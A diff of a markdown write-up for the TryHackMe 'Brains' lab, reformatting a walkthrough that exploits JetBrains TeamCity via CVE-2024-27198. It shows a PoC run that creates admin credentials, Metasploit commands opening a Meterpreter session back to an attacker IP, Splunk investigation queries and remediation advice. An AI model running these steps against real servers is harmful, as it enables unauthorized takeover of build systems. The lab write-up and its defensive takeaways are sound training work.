@@ -1,9 +1,9 @@
 # Brains - TryHackMe
 
-* **Platform:** TryHackMe
-* **Difficulty:** Easy
-* **Category:** Red Team / Boot2Root (CVE-2024-27198)
-* **Tools:** Nmap, Python PoC, Metasploit Framework (`multi/http/jetbrains_teamcity_rce_cve_2024_27198`)
+- **Platform:** TryHackMe
+- **Difficulty:** Easy
+- **Category:** Boot2Root & Incident Response (CVE-2024-27198 / Splunk)
+- **Tools:** Nmap, Python PoC, Metasploit Framework (`multi/http/jetbrains_teamcity_rce_cve_2024_27198`), Splunk
 
 ---
 
@@ -30,7 +30,7 @@ Using a custom Python proof-of-concept exploit targeting the semicolon path-pars
 
     python3 exploit.py -u http://<TARGET_IP>:50000
 
-* **Result:** Valid administrative credentials (`<ADMIN_USER>:<REDACTED_PASSWORD>`) and an API access token are generated, granting full access to the TeamCity web dashboard and projects.
+- **Result:** Valid administrative credentials (`<ADMIN_USER>:<REDACTED_PASSWORD>`) and an API access token are generated, granting full access to the TeamCity web dashboard and projects.
 
 ### Stage 2: Remote Code Execution via Metasploit
 To obtain an interactive shell on the underlying host, Metasploit's dedicated TeamCity RCE module is configured and executed:
@@ -41,7 +41,7 @@ To obtain an interactive shell on the underlying host, Metasploit's dedicated Te
     msf6 exploit(multi/http/jetbrains_teamcity_rce_cve_2024_27198) > set LHOST <ATTACKER_IP>
     msf6 exploit(multi/http/jetbrains_teamcity_rce_cve_2024_27198) > run
 
-* **Result:** A **Meterpreter** session opens on the target Linux host. Running `sysinfo` confirms the underlying Ubuntu server environment.
+- **Result:** A **Meterpreter** session opens on the target Linux host. Running `sysinfo` confirms the underlying Ubuntu server environment.
 
 ---
 
@@ -52,18 +52,12 @@ Enumerating the filesystem from the Meterpreter shell reveals two user directori
 1. `/home/teamcity`: Contains the TeamCity service installation and configuration data.
 2. `/home/ubuntu`: Contains the target user flag (`flag.txt`).
 
+Command execution:
+
     meterpreter > ls /home/ubuntu
     meterpreter > cat /home/ubuntu/flag.txt
 
-* **User Flag (`/home/ubuntu/flag.txt`):** `THM{REDACTED}`
-
----
-
-## 4. Remediation & Defensive Takeaways
-
-* **Patch Management:** Upgrade JetBrains TeamCity immediately to version **2023.11.4** or later to fix the URL path normalization flaw in CVE-2024-27198.
-* **Network Segmentation:** Isolate CI/CD build servers (`50000/tcp`) behind a VPN or internal network allowlist so administrative interfaces are never exposed directly.
-* **SIEM Detection (Splunk):** Monitor TeamCity HTTP access logs (`teamcity-server.log`) for anomalous `POST` requests containing `;.jsp` against `/app/rest/users` and alert on unauthorized `SYSTEM_ADMIN` account creation or malicious plugin uploads.
+- **User Flag (`/home/ubuntu/flag.txt`):** `THM{REDACTED}`
 
 ---
 
@@ -91,3 +85,11 @@ Inspecting Linux package manager logs (`dpkg.log`) in Splunk uncovers unauthoriz
     index=* sourcetype=dpkg "install"
 
 - **Artifact Identified:** Unauthorized package (`<REDACTED_PACKAGE>`) installed post-compromise.
+
+---
+
+## 5. Remediation & Defensive Takeaways
+
+- **Patch Management:** Upgrade JetBrains TeamCity immediately to version **2023.11.4** or later to fix the URL path normalization flaw in CVE-2024-27198.
+- **Network Segmentation:** Isolate CI/CD build servers (`50000/tcp`) behind a VPN or internal network allowlist so administrative interfaces are never exposed directly.
+- **SIEM Detection (Splunk):** Monitor TeamCity HTTP access logs (`teamcity-server.log`) for anomalous `POST` requests containing `;.jsp` against `/app/rest/users` and alert on unauthorized `SYSTEM_ADMIN` account creation or malicious plugin uploads.
